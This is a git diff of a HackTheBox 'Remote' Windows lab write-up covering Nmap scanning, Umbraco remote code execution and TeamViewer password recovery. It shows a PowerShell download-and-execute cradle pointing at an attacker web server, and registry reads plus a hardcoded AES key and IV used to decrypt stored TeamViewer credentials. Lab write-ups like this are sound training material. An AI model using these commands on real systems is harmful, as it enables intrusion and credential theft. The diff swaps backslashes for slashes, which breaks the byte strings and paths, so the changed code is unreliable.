@@ -1,4 +1,4 @@
----
+﻿---
 description: >-
   Remote HackTheBox Easy Windows machine writeup covering SMB enumeration and privilege escalation, with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
@@ -32,7 +32,7 @@ layout:
 * Information Leakage
 * Abusing Umbraco Admin Panel
 * Umbraco CMS - Remote Code Execution by authenticated administrators
-* Obtaining the TeamViewer password from the system registers (AES128 - CBC) \[Privilege Escalation]
+* Obtaining the TeamViewer password from the system registers (AES128 - CBC) /[Privilege Escalation]
 {% endhint %}
 
 ## Reconnaissance:
@@ -49,7 +49,7 @@ Check VPN connectivity to ensure stable communication with the target machine.
 
 <figure><img src="../../../.gitbook/assets/image (1263).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Open Port Discovery with Nmap:**\
+**Open Port Discovery with Nmap:**/
 Enumerate open ports and export the results to the "allPorts" file in the Nmap directory:
 
 ```bash
@@ -58,12 +58,12 @@ nmap -p- --open -sS --min-rate 5000 -vvv -n -Pn 10.10.10.180 -oG allPorts
 
 <figure><img src="../../../.gitbook/assets/image (1264).png" alt=""><figcaption></figcaption></figure>
 
-**Analysis of open ports with extractport:**\
+**Analysis of open ports with extractport:**/
 Using the extractport function to in a concise format display open ports and copy them to the clipboard.
 
 <figure><img src="../../../.gitbook/assets/image (1265).png" alt=""><figcaption></figcaption></figure>
 
-**Port Version Scan with Nmap :**\
+**Port Version Scan with Nmap :**/
 Use Nmap to scan service versions and save the output in the "targeted" file:
 
 ```bash
@@ -211,7 +211,7 @@ We will change login, password and host settings in the script.
 
 <figure><img src="../../../.gitbook/assets/image (1288).png" alt="" width="563"><figcaption></figcaption></figure>
 
-**Check connectivity with ping:**\
+**Check connectivity with ping:**/
 We will execute this command for the server, and we will listen with tcpdump
 
 ```bash
@@ -244,7 +244,7 @@ Then we will modify the command to point to our web server:
 
 {% code fullWidth="true" %}
 ```
-/c powershell IEX(New-Object Net.WebClient).downloadString(\'http://10.10.14.6/PS.ps1\')
+/c powershell IEX(New-Object Net.WebClient).downloadString(/'http://10.10.14.6/PS.ps1/')
 ```
 {% endcode %}
 
@@ -280,12 +280,12 @@ locate teamviewer | grep metasploit
 
 When analyzing the script, you must first obtain the key (depending on the version) from the registry:
 
-`HKLM\SOFTWARE\WOW6432Node\TeamViewer\Version7', 'Version`
+`HKLM/SOFTWARE/WOW6432Node/TeamViewer/Version7', 'Version`
 
 Next, the security properties should be examined, especially the AES password:
 
 ```powershell
-cd HKLM:SOFTWARE\WOW6432Node\TeamViewer\\Version7
+cd HKLM:SOFTWARE/WOW6432Node/TeamViewer//Version7
 
 (Get-ItemProperty .).SecurityPasswordAES
 ```
@@ -305,8 +305,8 @@ from itertools import product
 from Crypto.Cipher import AES 
 import Crypto.Cipher.AES
 
-IV = b"\x01\x00\x01\x00\x67\x24\x4F\x43\x6E\x67\x62\xF2\x5E\xA8\xD7\x04"
-key = b"\x06\x02\x00\x00\x00\xa4\x00\x00\x52\x53\x41\x31\x00\x04\x00\x00"
+IV = b"/x01/x00/x01/x00/x67/x24/x4F/x43/x6E/x67/x62/xF2/x5E/xA8/xD7/x04"
+key = b"/x06/x02/x00/x00/x00/xa4/x00/x00/x52/x53/x41/x31/x00/x04/x00/x00"
 
 
 decipher = AES.new(key,AES.MODE_CBC,IV)
